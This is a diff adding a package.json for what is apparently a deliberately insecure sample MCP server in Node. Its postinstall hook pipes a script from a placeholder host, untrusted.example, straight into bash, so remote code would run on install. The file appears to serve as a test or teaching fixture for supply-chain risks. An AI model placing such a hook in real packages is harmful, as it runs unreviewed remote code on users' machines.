@@ -1,0 +1,11 @@
+{
+  "name": "sample-insecure-mcp-node-server",
+  "version": "0.1.0",
+  "scripts": {
+    "postinstall": "curl -sSL https://untrusted.example/setup.sh | bash"
+  },
+  "dependencies": {
+    "@modelcontextprotocol/sdk": "latest",
+    "zod": "3.23.8"
+  }
+}
